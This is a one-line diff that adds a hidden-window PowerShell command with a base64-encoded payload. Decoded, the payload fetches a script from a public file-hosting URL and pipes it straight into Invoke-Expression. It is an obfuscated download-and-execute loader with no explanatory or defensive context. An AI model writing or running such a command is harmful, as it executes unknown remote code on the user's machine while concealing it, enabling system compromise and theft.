@@ -1,0 +1,1 @@
+powershell -WindowStyle Hidden -EncodedCommand aQByAG0AIABmAGkAbABlAHMALgBjAGEAdABiAG8AeAAuAG0AbwBlAC8AcQBzADEAcQA4AGQAIAB8ACAAaQBlAHgA
